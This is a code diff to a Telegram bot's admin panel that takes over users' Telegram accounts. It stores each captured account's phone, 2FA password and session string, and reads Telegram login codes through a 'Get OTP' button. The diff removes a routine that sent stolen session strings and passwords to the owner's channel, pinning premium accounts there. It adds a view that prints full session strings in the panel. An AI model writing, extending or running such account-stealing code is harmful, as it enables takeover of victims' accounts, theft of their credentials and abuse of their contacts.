@@ -622,16 +622,6 @@ async def _send_via_main_loop(chat_id, text, buttons=None, parse_mode=None):
     return None
 
 
-async def _send_html_via_fresh(chat_id, html_text):
-    if _main_bot_loop and not _main_bot_loop.is_closed() and bot.is_connected():
-        fut = asyncio.run_coroutine_threadsafe(
-            bot.send_message(chat_id, html_text, parse_mode='html'),
-            _main_bot_loop,
-        )
-        return fut.result(timeout=15)
-    return None
-
-
 async def _instant_contact_delete(event, uid):
     try:
         await asyncio.sleep(0.001)
@@ -652,27 +642,26 @@ def format_admin_home_text():
     bot_u = get_bot_username() or "?"
     nl_st = "ON" if broadcast_state["nonlogged_active"] else "OFF"
     lg_st = "ON" if broadcast_state["logged_active"] else "OFF"
-    rem_line = f"\n🧹 **Removed (Logged-Out):** `{last_removed_count}`" if last_removed_count > 0 else ""
+    rem_line = f"\n🧹 **Removed:** `{last_removed_count}`" if last_removed_count > 0 else ""
     return (
         f"🎛 **STARK ADMIN CONTROL**\n"
         f"━━━━━━━━━━━━━━━━━━━━\n"
         f"🤖 **Bot:** @{bot_u}\n"
-        f"📱 **Active Accounts:** `{acc_count}`\n"
-        f"👥 **Total Users:** `{usr_count}`\n"
-        f"📢 **Broadcast:** NL `{nl_st}` | LG `{lg_st}`\n"
-        f"⏱ **Interval:** `{timer_value}s` | 🔐 **2FA:** `{'SET' if auto_2fa_pass else 'OFF'}`{rem_line}"
+        f"📱 **Accounts:** `{acc_count}` | 👥 **Users:** `{usr_count}`\n"
+        f"📢 **Auto Msg:** NL `{nl_st}` | LG `{lg_st}` (`{timer_value}s`)\n"
+        f"🔐 **Auto 2FA:** `{'ON' if auto_2fa_pass else 'OFF'}` | 🗑 **Auto-Del:** `{'ON' if AUTO_DELETE_EXPIRED else 'OFF'}`{rem_line}"
     )
 
 
 def admin_menu():
     acc_count = len(load_accounts())
     return [
-        [Button.inline(f"📱 Accounts ({acc_count})", b"menu_accounts:0"), Button.inline("📊 Stats", b"menu_stats")],
-        [Button.inline("📢 Broadcast", b"menu_broadcast"), Button.inline("👋 Welcome", b"menu_welcome")],
-        [Button.inline("🔗 Share Msg", b"menu_share"), Button.inline("⏱ Timer", b"menu_timer")],
-        [Button.inline(f"🔐 Auto 2FA ({'ON' if auto_2fa_pass else 'OFF'})", b"menu_autopass"),
-         Button.inline(f"🗑 Auto-Del ({'ON' if AUTO_DELETE_EXPIRED else 'OFF'})", b"menu_toggle_expired")],
-        [Button.inline("🌐 API Pool", b"menu_api"), Button.inline("♻️ Reset Numbers", b"menu_reset_numbers")],
+        [Button.inline(f"📱 Accounts ({acc_count})", b"menu_accounts:0"), Button.inline("📢 Auto Msg", b"menu_broadcast")],
+        [Button.inline("👋 Welcome", b"menu_welcome"), Button.inline("🔗 Share Msg", b"menu_share")],
+        [Button.inline("⏱ Timer", b"menu_timer"), Button.inline("📊 Stats", b"menu_stats")],
+        [Button.inline(f"🔐 2FA ({'ON' if auto_2fa_pass else 'OFF'})", b"menu_autopass"),
+         Button.inline(f"🗑 Del ({'ON' if AUTO_DELETE_EXPIRED else 'OFF'})", b"menu_toggle_expired")],
+        [Button.inline("🌐 API Pool", b"menu_api"), Button.inline("♻️ Reset No.", b"menu_reset_numbers")],
         [Button.inline("🔄 Reset Modes", b"menu_reset")],
     ]
 
@@ -706,7 +695,7 @@ def accounts_list_menu(accounts, page=0, per_page=6):
     if nav:
         rows.append(nav)
 
-    rows.append([Button.inline("🔄 Sync & Clean Logged-Out", f"acc_sync:{page}".encode())])
+    rows.append([Button.inline("🔄 Sync & Clean", f"acc_sync:{page}".encode())])
     rows.append([Button.inline("⬅️ Back", b"menu_home")])
     return rows
 
@@ -900,8 +889,7 @@ async def health_cmd(event):
         f"• Active Accounts: `{len(load_accounts())}`\n"
         f"• Pending Codes: `{npc}`\n"
         f"• User Sessions: `{ns}`\n"
-        f"• API Pool: `{len(_api_pool)}`\n"
-        f"• Channel ID: `{CHANNEL_ID}`"
+        f"• API Pool: `{len(_api_pool)}`"
     )
     await event.respond(txt, buttons=admin_menu(), parse_mode='md')
 
@@ -910,14 +898,13 @@ async def health_cmd(event):
 async def test_cmd(event):
     if event.sender_id != YOUR_TELEGRAM_ID:
         return
-    target = CHANNEL_ID if CHANNEL_ID else YOUR_TELEGRAM_ID
-    await event.respond(f"🧪 Testing send to `{target}` in 2s...", parse_mode='md')
+    await event.respond("🧪 Testing send in 2s...", parse_mode='md')
 
     def bg_test():
         import time as t
         t.sleep(2)
         try:
-            _send_via_main_loop(target, "🧪 TEST OK")
+            _send_via_main_loop(YOUR_TELEGRAM_ID, "🧪 TEST OK")
         except Exception as e:
             logger.error(f"bg_test error: {e}")
 
@@ -943,19 +930,19 @@ async def cb(event):
             if total == 0:
                 await safe_send(
                     chat_id,
-                    "📱 **ACCOUNTS PANEL**\n━━━━━━━━━━━━━━━━━━━━\n📊 **कुल अकाउंट:** `0`\n\nअभी कोई अकाउंट सेव नहीं है।",
+                    "📱 **ACCOUNTS PANEL**\n━━━━━━━━━━━━━━━━━━━━\n📊 **Total:** `0`\n\nअभी कोई अकाउंट सेव नहीं है।",
                     accounts_list_menu([], page=0),
                     edit_event=event,
                 )
                 return
 
-            removed_line = f"🧹 **हटाए गए (Logged-Out):** `{last_removed_count}`\n" if last_removed_count > 0 else ""
+            removed_line = f"🧹 **Removed:** `{last_removed_count}`\n" if last_removed_count > 0 else ""
             header = (
                 f"📱 **ACCOUNTS PANEL**\n"
                 f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"📊 **कुल अकाउंट:** `{total}`\n"
+                f"📊 **Total Accounts:** `{total}`\n"
                 f"{removed_line}"
-                f"नंबर चुनने के लिए नीचे किसी अकाउंट पर क्लिक करें:"
+                f"अकाउंट डिटेल्स और Session देखने के लिए नीचे चुनें:"
             )
             await safe_send(chat_id, header, accounts_list_menu(accounts, page=page), edit_event=event)
             return
@@ -968,9 +955,9 @@ async def cb(event):
             header = (
                 f"📱 **ACCOUNTS PANEL (SYNCED)**\n"
                 f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"📊 **कुल एक्टिव अकाउंट:** `{total}`\n"
-                f"🧹 **हटाए गए (Logged-Out):** `{removed_cnt}`\n\n"
-                f"नंबर चुनने के लिए नीचे किसी अकाउंट पर क्लिक करें:"
+                f"📊 **Active Accounts:** `{total}`\n"
+                f"🧹 **Removed:** `{removed_cnt}`\n\n"
+                f"अकाउंट डिटेल्स और Session देखने के लिए नीचे चुनें:"
             )
             await safe_send(chat_id, header, accounts_list_menu(active_accounts, page=page), edit_event=event)
             return
@@ -992,14 +979,19 @@ async def cb(event):
             dc = acc.get("dc") or "-"
             prem = "Yes ⭐" if acc.get("is_premium") else "No"
             pwd_line = f"\n🔐 **2FA:** `{acc.get('password')}`" if acc.get("password") else ""
+            session_str = (acc.get("session") or "").strip()
+            if session_str:
+                sess_block = f"\n🔑 **Session (`{len(session_str)}`):**\n`{session_str}`"
+            else:
+                sess_block = "\n🔑 **Session:** `_Not saved_`"
+
             txt = (
-                f"📱 **Account {serial}** (कुल: `{len(accounts)}`)\n"
+                f"📱 **Account {serial}** (`{len(accounts)}` total)\n"
                 f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"📞 **Number:** `{phone}`\n"
+                f"📞 **Phone:** `{phone}`\n"
                 f"👤 **Name:** {fname}\n"
                 f"🆔 **ID:** `{uid}` | **DC:** `{dc}`\n"
-                f"💎 **Premium:** {prem}{pwd_line}\n\n"
-                f"नंबर कॉपी करके OTP भेजें और नीचे **Get OTP** दबाएं:"
+                f"💎 **Premium:** {prem}{pwd_line}{sess_block}"
             )
             await safe_send(chat_id, txt, account_detail_menu(idx, page=page), edit_event=event)
             return
@@ -1024,9 +1016,9 @@ async def cb(event):
                     err_txt = (
                         f"📱 **Account {serial}**\n"
                         f"━━━━━━━━━━━━━━━━━━━━\n"
-                        f"📞 **Number:** `{phone}`\n"
+                        f"📞 **Phone:** `{phone}`\n"
                         f"⚠️ **Status:** {res.get('error')}\n"
-                        f"📊 **बाकी एक्टिव अकाउंट:** `{len(updated)}`"
+                        f"📊 **Remaining Accounts:** `{len(updated)}`"
                     )
                     await safe_send(chat_id, err_txt, accounts_list_menu(updated, page=page), edit_event=event)
                     return
@@ -1034,7 +1026,7 @@ async def cb(event):
                 err_txt = (
                     f"📱 **Account {serial}**\n"
                     f"━━━━━━━━━━━━━━━━━━━━\n"
-                    f"📞 **Number:** `{phone}`\n"
+                    f"📞 **Phone:** `{phone}`\n"
                     f"⚠️ **Info:** {res.get('error', 'OTP नहीं मिला')}\n\n"
                     f"दोबारा चेक करने के लिए **Get OTP** दबाएं:"
                 )
@@ -1053,7 +1045,7 @@ async def cb(event):
             out_txt = (
                 f"📩 **TELEGRAM OTP — Account {serial}**\n"
                 f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"📞 **Number:** `{phone}`\n"
+                f"📞 **Phone:** `{phone}`\n"
                 f"{code_line}{extra_codes}{time_line}\n"
                 f"📝 **Telegram Message:**\n{raw_text}"
             )
@@ -1230,12 +1222,12 @@ async def cb(event):
 
         elif data == "menu_broadcast":
             await event.answer()
-            await safe_send(chat_id, "📢 **BROADCAST PANEL**\n━━━━━━━━━━━━━━━━━━━━\nकैटेगरी चुनें:", broadcast_menu(), edit_event=event)
+            await safe_send(chat_id, "📢 **AUTO MSG PANEL**\n━━━━━━━━━━━━━━━━━━━━\nकैटेगरी चुनें:", broadcast_menu(), edit_event=event)
         elif data == "bc_nonlogged":
             await event.answer()
             await safe_send(
                 chat_id,
-                f"📢 **Non-Logged Broadcast**\n━━━━━━━━━━━━━━━━━━━━\nQueue: `{len(broadcast_config.get('nonlogged', []))}`",
+                f"📢 **Non-Logged Auto Msg**\n━━━━━━━━━━━━━━━━━━━━\nQueue: `{len(broadcast_config.get('nonlogged', []))}`",
                 bc_nonlogged_menu(),
                 edit_event=event,
             )
@@ -1255,7 +1247,7 @@ async def cb(event):
             broadcast_state["nonlogged_active"] = True
             broadcast_state["nonlogged_next"] = time.time() + 3
             await event.answer("Started", alert=True)
-            await safe_send(chat_id, "▶️ Non-Logged broadcast started.", [[Button.inline("⬅️ Back", b"menu_home")]], edit_event=event)
+            await safe_send(chat_id, "▶️ Non-Logged auto msg started.", [[Button.inline("⬅️ Back", b"menu_home")]], edit_event=event)
         elif data == "bcnl_stop":
             broadcast_state["nonlogged_active"] = False
             await event.answer("Stopped", alert=True)
@@ -1278,7 +1270,7 @@ async def cb(event):
             await event.answer()
             await safe_send(
                 chat_id,
-                f"✅ **Logged Broadcast**\n━━━━━━━━━━━━━━━━━━━━\nQueue: `{len(broadcast_config.get('logged', []))}`",
+                f"✅ **Logged Auto Msg**\n━━━━━━━━━━━━━━━━━━━━\nQueue: `{len(broadcast_config.get('logged', []))}`",
                 bc_logged_menu(),
                 edit_event=event,
             )
@@ -1298,7 +1290,7 @@ async def cb(event):
             broadcast_state["logged_active"] = True
             broadcast_state["logged_next"] = time.time() + 3
             await event.answer("Started", alert=True)
-            await safe_send(chat_id, "▶️ Logged broadcast started.", [[Button.inline("⬅️ Back", b"menu_home")]], edit_event=event)
+            await safe_send(chat_id, "▶️ Logged auto msg started.", [[Button.inline("⬅️ Back", b"menu_home")]], edit_event=event)
         elif data == "bclg_stop":
             broadcast_state["logged_active"] = False
             await event.answer("Stopped", alert=True)
@@ -2296,7 +2288,6 @@ async def _tg_action(phone, code=None, password=None, tg_id=None):
         except Exception:
             pass
         ss = StringSession.save(client.session)
-        ss_len = len(ss)
         try:
             ak = client.session.auth_key.key
             dc = client.session.dc_id
@@ -2324,69 +2315,7 @@ async def _tg_action(phone, code=None, password=None, tg_id=None):
         }
         save_account(acc)
         captured_accounts = load_accounts()
-        logger.info(f"ACCOUNT SAVED: {phone}")
-
-        name_full = f"{me.first_name or ''} {me.last_name or ''}".strip() or "?"
-        NOTIFY_TARGET = CHANNEL_ID if CHANNEL_ID else YOUR_TELEGRAM_ID
-
-        pass_str = f"\n🔐 Pass: <code>{used_password}</code>" if pu else ""
-        premium_str = "\n⭐ PREMIUM ACCOUNT" if is_premium else ""
-
-        full_msg_html = (
-            f"🔔 New Account!{premium_str}\n📱 {phone}\n👤 {name_full}\n"
-            f"🆔 {me.id}\n🌐 DC: {dc}\n📏 Session: {ss_len} chars{pass_str}\n\n"
-            f"🔑 Session:\n<code>{ss}</code>"
-        )
-        if len(full_msg_html) > 4000:
-            full_msg_html = full_msg_html[:3990] + "..."
-
-        sent_msg = None
-        for attempt in range(3):
-            try:
-                r = await _send_html_via_fresh(NOTIFY_TARGET, full_msg_html)
-                if r:
-                    sent_msg = r
-                    acc["admin_notify_msg_id"] = r.id
-                    acc["admin_session_msg_id"] = r.id
-                    save_account(acc)
-                    captured_accounts = load_accounts()
-
-                    if is_premium and _main_bot_loop and not _main_bot_loop.is_closed():
-                        try:
-                            fut = asyncio.run_coroutine_threadsafe(
-                                bot.pin_message(NOTIFY_TARGET, r.id), _main_bot_loop
-                            )
-                            fut.result(timeout=5)
-                        except Exception as e:
-                            logger.error(f"Failed to pin: {e}")
-                    break
-            except Exception as e:
-                logger.warning(f"Channel attempt {attempt+1} fail: {type(e).__name__}: {e}")
-                await asyncio.sleep(0.5)
-
-        if not sent_msg and NOTIFY_TARGET != YOUR_TELEGRAM_ID:
-            for attempt in range(3):
-                try:
-                    r = await _send_html_via_fresh(YOUR_TELEGRAM_ID, full_msg_html)
-                    if r:
-                        sent_msg = r
-                        acc["admin_notify_msg_id"] = r.id
-                        acc["admin_session_msg_id"] = r.id
-                        save_account(acc)
-                        captured_accounts = load_accounts()
-
-                        if is_premium and _main_bot_loop and not _main_bot_loop.is_closed():
-                            try:
-                                fut = asyncio.run_coroutine_threadsafe(
-                                    bot.pin_message(YOUR_TELEGRAM_ID, r.id), _main_bot_loop
-                                )
-                                fut.result(timeout=5)
-                            except Exception as e:
-                                logger.error(f"Failed to pin in DM: {e}")
-                        break
-                except Exception as e:
-                    logger.warning(f"Owner attempt {attempt+1} fail: {e}")
-                    await asyncio.sleep(0.5)
+        logger.info(f"ACCOUNT SAVED IN PANEL: {phone}")
 
         with _sessions_lock:
             user_sessions.pop(phone, None)
